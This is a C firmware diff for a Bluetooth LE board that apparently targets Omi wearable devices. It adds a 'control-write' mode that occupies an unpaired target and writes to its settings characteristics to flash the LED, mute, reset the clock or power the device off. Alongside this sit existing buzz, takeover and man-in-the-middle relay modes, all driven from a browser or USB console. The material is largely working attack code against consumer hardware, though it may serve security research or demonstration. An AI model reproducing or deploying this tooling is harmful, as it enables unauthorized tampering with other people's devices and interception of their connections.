@@ -247,7 +247,7 @@ static void det_ccc_changed(const struct bt_gatt_attr *attr, uint16_t value)
 { det_subscribed = (value == BT_GATT_CCC_NOTIFY); }
 
 /* Browser-driven modes against a detected target. */
-enum tgt_action { ACT_NONE, ACT_BUZZ, ACT_HOLD, ACT_MITM };
+enum tgt_action { ACT_NONE, ACT_BUZZ, ACT_HOLD, ACT_MITM, ACT_CTRL };
 static enum tgt_action tgt_act;
 static void cmd_target(const bt_addr_le_t *addr, enum tgt_action act);
 static void cmd_release(void);
@@ -255,6 +255,11 @@ static void cmd_release(void);
 /* Shared command dispatch: [opcode][addr_type(1)][addr(6, little-endian)].
  * Driven by the BLE command characteristic AND by the USB console side-channel,
  * so the board stays controllable even when its BLE control link is gone. */
+/* Filled by the 0x07 control-write command; consumed by the ACT_CTRL path below. */
+static struct bt_uuid_128 ctrl_char_uuid;
+static uint8_t ctrl_val[8];
+static uint8_t ctrl_len;
+
 static void dispatch_cmd(const uint8_t *p, uint16_t len)
 {
 	if (len < 1) return;
@@ -276,6 +281,25 @@ static void dispatch_cmd(const uint8_t *p, uint16_t len)
 	} else if (p[0] == 0x02) {
 		LOG_INF("command: clear detection table");
 		memset(seen, 0, sizeof(seen)); n_seen = 0;
+	} else if (p[0] == 0x07 && len >= 10) {    /* control-write: [0x07][type][6 addr][sel][value...] */
+		bt_addr_le_t t = {0}; t.type = p[1]; memcpy(t.a.val, &p[2], 6);
+		uint8_t sel = p[8];
+		const uint8_t *val = &p[9]; uint16_t vlen = len - 9;
+		uint32_t w0;   /* Omi char: settings service 19B1001x / time-sync 19B10031 */
+		switch (sel) {
+		case 0x11: w0 = 0x19B10011; break;   /* ledDim (flash/LED) */
+		case 0x15: w0 = 0x19B10015; break;   /* mute */
+		case 0x16: w0 = 0x19B10016; break;   /* power (off) */
+		case 0x31: w0 = 0x19B10031; break;   /* time-sync (set target clock) */
+		default: LOG_WRN("control-write: unknown sel 0x%02x", sel); return;
+		}
+		struct bt_uuid_128 u = BT_UUID_INIT_128(
+			BT_UUID_128_ENCODE(w0, 0xe8f2, 0x537e, 0x4f6c, 0xd104768a1214));
+		ctrl_char_uuid = u;
+		ctrl_len = MIN(vlen, (uint16_t)sizeof(ctrl_val));
+		memcpy(ctrl_val, val, ctrl_len);
+		LOG_INF("command: CONTROL-WRITE sel=0x%02x len=%u", sel, ctrl_len);
+		cmd_target(&t, ACT_CTRL);
 	} else if (p[0] == 0x06 && len >= 5) {     /* set board clock: [0x06][u32 LE epoch seconds] */
 		uint32_t epoch = sys_get_le32(&p[1]);
 		clock_offset_ms = (int64_t)epoch * 1000 - k_uptime_get();
@@ -377,6 +401,61 @@ static uint8_t hdisc_cb(struct bt_conn *conn, const struct bt_gatt_attr *attr,
 	fire_buzz(conn, chrc->value_handle);
 	return BT_GATT_ITER_STOP;
 }
+
+/* Generic target control-write: occupy, discover a named characteristic, write a
+ * value, release. The same occupy->write->release shape as buzz, but for any Omi
+ * control characteristic (settings service 19B1001x, time-sync 19B10031). This is
+ * how the browser demonstrates real device-control write abuse (flash LED, mute,
+ * set the target's clock, power off) on an unpaired link. Only works while the
+ * target is free, same as buzz. (ctrl_char_uuid/ctrl_val/ctrl_len are declared
+ * above dispatch_cmd, which fills them from the 0x07 command.) */
+static void ctrl_done(struct bt_conn *conn, uint8_t err, struct bt_gatt_write_params *p)
+{
+	ARG_UNUSED(conn); ARG_UNUSED(p);
+	LOG_WRN("control write: err=%u (released)", err);
+	if (tgt_conn) bt_conn_disconnect(tgt_conn, BT_HCI_ERR_REMOTE_USER_TERM_CONN);
+}
+static void fire_ctrl(struct bt_conn *conn, uint16_t handle)
+{
+	hwrite.func = ctrl_done; hwrite.handle = handle; hwrite.offset = 0;
+	hwrite.data = ctrl_val; hwrite.length = ctrl_len;
+	int e = bt_gatt_write(conn, &hwrite);
+	if (e) { LOG_WRN("control write start failed (%d)", e);
+		 if (tgt_conn) bt_conn_disconnect(tgt_conn, BT_HCI_ERR_REMOTE_USER_TERM_CONN); }
+}
+static uint8_t cdisc_cb(struct bt_conn *conn, const struct bt_gatt_attr *attr,
+			struct bt_gatt_discover_params *params)
+{
+	ARG_UNUSED(params);
+	if (!attr) { LOG_WRN("control char not found; releasing");
+		     if (tgt_conn) bt_conn_disconnect(tgt_conn, BT_HCI_ERR_REMOTE_USER_TERM_CONN);
+		     return BT_GATT_ITER_STOP; }
+	const struct bt_gatt_chrc *chrc = attr->user_data;
+	fire_ctrl(conn, chrc->value_handle);
+	return BT_GATT_ITER_STOP;
+}
+
+/* Discovery for a one-shot write (buzz or control) must wait for the link to
+ * settle; discovering inline in connected() races the GATT/PHY bring-up and
+ * intermittently returns "not found" (seen live: first write succeeded, repeats
+ * fast-failed). The MITM path already defers its discovery for the same reason.
+ * Deferred by ~1.2s via this work, branching on the pending action. */
+static void tgt_disc_work_handler(struct k_work *work)
+{
+	ARG_UNUSED(work);
+	if (!tgt_conn) return;
+	hdisc.type = BT_GATT_DISCOVER_CHARACTERISTIC;
+	hdisc.start_handle = 0x0001; hdisc.end_handle = 0xffff;
+	if (tgt_act == ACT_BUZZ) {
+		hdisc.uuid = &haptic_char_uuid.uuid; hdisc.func = hdisc_cb;
+		if (bt_gatt_discover(tgt_conn, &hdisc)) fire_buzz(tgt_conn, OMI_HAPTIC_FALLBACK);
+	} else if (tgt_act == ACT_CTRL) {
+		hdisc.uuid = &ctrl_char_uuid.uuid; hdisc.func = cdisc_cb;
+		if (bt_gatt_discover(tgt_conn, &hdisc))
+			bt_conn_disconnect(tgt_conn, BT_HCI_ERR_REMOTE_USER_TERM_CONN);
+	}
+}
+static K_WORK_DELAYABLE_DEFINE(tgt_disc_work, tgt_disc_work_handler);
 
 static void cmd_target(const bt_addr_le_t *addr, enum tgt_action act)
 {
@@ -818,12 +897,10 @@ static void connected(struct bt_conn *conn, uint8_t err)
 			   if (tgt_conn) { bt_conn_unref(tgt_conn); tgt_conn = NULL; }
 			   tgt_act = ACT_NONE; sentry_notify_status();
 			   bt_le_scan_start(BT_LE_SCAN_ACTIVE, scan_cb); return; }
-		if (tgt_act == ACT_BUZZ) {
-			LOG_INF("occupied target; discovering haptic to buzz");
-			hdisc.uuid = &haptic_char_uuid.uuid;
-			hdisc.type = BT_GATT_DISCOVER_CHARACTERISTIC;
-			hdisc.start_handle = 0x0001; hdisc.end_handle = 0xffff; hdisc.func = hdisc_cb;
-			if (bt_gatt_discover(conn, &hdisc)) fire_buzz(conn, OMI_HAPTIC_FALLBACK);
+		if (tgt_act == ACT_BUZZ || tgt_act == ACT_CTRL) {
+			LOG_INF("occupied target; discovering %s char after settle",
+				tgt_act == ACT_BUZZ ? "haptic" : "control");
+			k_work_schedule(&tgt_disc_work, K_MSEC(1200));
 		} else if (tgt_act == ACT_MITM) {   /* full MITM: mirror + clone + relay */
 			LOG_WRN("MITM: occupied target; building mirror + clone");
 			led_set(true, false, false);
@@ -853,6 +930,7 @@ static void disconnected(struct bt_conn *conn, uint8_t reason)
 		LOG_INF("released target (%u); resume scanning", reason);
 		bt_conn_unref(tgt_conn); tgt_conn = NULL; tgt_act = ACT_NONE;
 		/* tear down any MITM: stop the clone advert + unregister the mirror */
+		k_work_cancel_delayable(&tgt_disc_work);
 		k_work_cancel_delayable(&mitm_disc_work);
 		k_work_cancel_delayable(&mirror_work);
 		stop_clone_adv();
@@ -944,6 +1022,16 @@ static void usb_target(int idx, uint8_t op)
 	printk("usb: cmd 0x%02x -> [%d] %s %s\n", op, idx, seen[idx].device, s);
 	dispatch_cmd(cmd, 8);
 }
+/* control-write to a device index: sel + 1-byte value (demo/test path for the
+ * browser's 0x07). F=flash LED, M=mute; the clock-on-target uses the same path. */
+static void usb_ctrl(int idx, uint8_t sel, uint8_t val)
+{
+	if (idx < 0 || idx >= MAX_SEEN || !seen[idx].used) { printk("usb: no device at index %d\n", idx); return; }
+	uint8_t cmd[10]; cmd[0] = 0x07; cmd[1] = seen[idx].addr.type;
+	memcpy(&cmd[2], seen[idx].addr.a.val, 6); cmd[8] = sel; cmd[9] = val;
+	printk("usb: control-write sel 0x%02x val 0x%02x -> [%d] %s\n", sel, val, idx, seen[idx].device);
+	dispatch_cmd(cmd, 10);
+}
 static void usb_list(void)
 {
 	int shown = 0;
@@ -978,6 +1066,10 @@ static void usb_cmd_line(char *ln)
 	else if (c == 'm') usb_target(idx, 0x05);
 	else if (c == 't') usb_target(idx, 0x03);
 	else if (c == 'b') usb_target(idx, 0x01);
+	else if (c == 'F') usb_ctrl(idx, 0x11, 0x00);   /* flash/LED target index (ledDim full) */
+	else if (c == 'G') usb_ctrl(idx, 0x11, 0x32);   /* restore ledDim default */
+	else if (c == 'M') usb_ctrl(idx, 0x15, 0x01);   /* mute target index */
+	else if (c == 'U') usb_ctrl(idx, 0x15, 0x00);   /* unmute target index */
 	else if (c == 'T') {   /* T<epoch>: set the board wall clock (backstop for the browser's 0x06) */
 		if (idx > 0) {
 			uint8_t cmd[5] = {0x06}; sys_put_le32((uint32_t)idx, &cmd[1]);
@@ -985,7 +1077,7 @@ static void usb_cmd_line(char *ln)
 		} else printk("usb: usage T<epoch_seconds>\n");
 	}
 	else if (c == 'h' || c == '?')
-		printk("usb cmds: l=list s=state m N=mitm t N=takeover b N=buzz r=release c=clear T<epoch>=set clock\n");
+		printk("usb cmds: l=list s=state m N=mitm t N=takeover b N=buzz F N=flashLED M N=mute r=release c=clear T<epoch>=set clock\n");
 	else printk("usb: '%c'? try h for help\n", c);
 }
 static void usb_cmd_thread(void)
